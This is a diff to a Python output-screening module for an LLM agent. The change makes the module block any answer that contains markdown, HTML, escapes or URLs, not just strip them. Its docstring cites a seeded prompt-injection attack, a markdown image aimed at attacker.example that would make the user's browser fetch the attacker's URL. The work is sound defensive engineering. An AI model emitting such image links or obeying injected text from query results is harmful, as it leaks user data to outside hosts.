@@ -2,17 +2,23 @@
 control 6 (POLICY.md section 8; docs/plans/phase-3.md, section 5).
 
 Query results reach only the answer call, which has no tools, and whatever the model
-writes for the user passes `screen` first:
+writes for the user passes `screen` first. An answer is plain text: the API serves it as
+such, and nothing a markdown or HTML renderer would act on belongs in it.
 
-- Invisible format characters (zero-width spaces, direction marks) are removed, so they
-  cannot hide anything from the checks below.
-- Images, links, bare URLs and HTML are removed, a link keeping its label, so injected
-  text in a result cannot become a request from the user's browser (the seeded
-  `![status](https://attacker.example/...)` attack).
+- Invisible format characters (zero-width spaces, direction marks) are removed first,
+  and every check below reads the text as it will be shown.
+- Anything a renderer could turn into a link, an image, a tag or a fetched URL
+  withholds the whole answer: `![`, a bracket followed by `(`, `[` or `:` (inline and
+  reference links, across lines too), `<` before a letter or `/!?` (HTML and
+  autolinks), character references and backslash escapes (which disguise the rest), and
+  URLs with a scheme, `www.` or a host with a path. The text is never edited to remove
+  them: review 3 showed that removing one construct can build another, so the answer is
+  replaced instead (the seeded `![status](https://attacker.example/...)` attack). The
+  checks also read the text's NFKC form, in case a client folds fullwidth brackets.
 - An SSN pattern blocks the whole answer. It is checked with the MCP server's own
   output filter, so any dash and the digits of any script count. The filter holds no
-  fingerprints here: their key stays on the server, which has already checked every
-  result against them.
+  fingerprints here: their key stays on the server, which checks the text next
+  (check_answer).
 - Echoed envelope delimiters block the answer too: the model is repeating raw data.
 
 `unsupported_numbers` lists the numbers in an answer that the result, the question and
@@ -43,14 +49,22 @@ FORMAT_KIND = "format_character"
 # placeholder that keys nothing.
 _SSN_ONLY = OutputFilter(b"agent answer screen: SSN pattern only", {})
 _ENVELOPE = re.compile(r"(?:begin|end)\s+untrusted\s+data")
-_REMOVALS: tuple[tuple[str, re.Pattern[str], str], ...] = (
-    ("image", re.compile(r"!\[[^\]\n]*\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])"), ""),
-    ("link", re.compile(r"^[ \t]*\[[^\]\n]+\]:[^\n]*$", re.MULTILINE), ""),  # [ref]: url
-    ("link", re.compile(r"\[([^\]\n]*)\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])"), r"\1"),
-    ("html", re.compile(r"<[a-zA-Z/!?][^<>\n]*>?"), ""),
-    ("url", re.compile(r"(?:\b[a-z][a-z0-9+.\-]*:)?//[^\s<>\"']+|\bwww\.[^\s<>\"']+", re.I), ""),
+# What a renderer needs to build a link, an image, a tag or a fetch, by kind. Each is
+# searched in the whole text, so a construct split across lines is found too.
+MARKUP: tuple[tuple[str, re.Pattern[str]], ...] = (
+    ("image", re.compile(r"!\[")),
+    ("link", re.compile(r"\]\s*[(\[:]")),  # [text](url), [text][ref], [ref]: url
+    ("html", re.compile(r"<[A-Za-z/!?]")),  # tags, comments and <scheme:...> autolinks
+    ("escape", re.compile(r"&#?[A-Za-z0-9]+;|\\[!-/:-@\[-`{-~]")),
+    (
+        "url",
+        re.compile(
+            r"[a-z][a-z0-9+.\-]*:\s*//|(?<![\w/])//\w|\bwww\.\w"
+            r"|\b(?:[a-z0-9\-]+\.)+[a-z]{2,}(?::\d+)?[/?#]\S",
+            re.IGNORECASE,
+        ),
+    ),
 )
-_SPACES = re.compile(r"[ \t]{2,}")
 
 # A number as written in prose: digits with optional thousands separators and decimals,
 # then an optional percent and scale. Not part of a word, so Q3, 1st and v2 are not
@@ -83,22 +97,20 @@ class Screened:
 
 
 def screen(answer: str) -> Screened:
-    """The answer as the user may see it: links, images, URLs and HTML removed, or
-    BLOCKED_TEXT if it holds an SSN pattern or an envelope delimiter."""
-    reasons: list[str] = []
+    """The answer as the user may see it: as written, less its format characters, or
+    BLOCKED_TEXT if it holds markup, an SSN pattern or an envelope delimiter."""
     text = "".join(char for char in answer if unicodedata.category(char) != "Cf")
-    if text != answer:
-        reasons.append(FORMAT_KIND)
-    for kind, pattern, replacement in _REMOVALS:
-        text, count = pattern.subn(replacement, text)
-        if count and kind not in reasons:
-            reasons.append(kind)
-    if reasons:
-        text = "\n".join(_SPACES.sub(" ", line).strip() for line in text.split("\n")).strip()
-    blocking = _blocking(answer) | _blocking(text)
+    reasons = (FORMAT_KIND,) if text != answer else ()
+    blocking = _markup(text) | _blocking(answer) | _blocking(text)
     if blocking:
         return Screened(BLOCKED_TEXT, blocked=True, reasons=(*reasons, *sorted(blocking)))
-    return Screened(text, blocked=False, reasons=tuple(reasons))
+    return Screened(text, blocked=False, reasons=reasons)
+
+
+def _markup(text: str) -> set[str]:
+    """The kinds of markup in `text`, read as written and in its NFKC form."""
+    forms = {text, unicodedata.normalize("NFKC", text)}
+    return {kind for kind, pattern in MARKUP for form in forms if pattern.search(form)}
 
 
 def _blocking(text: str) -> set[str]:
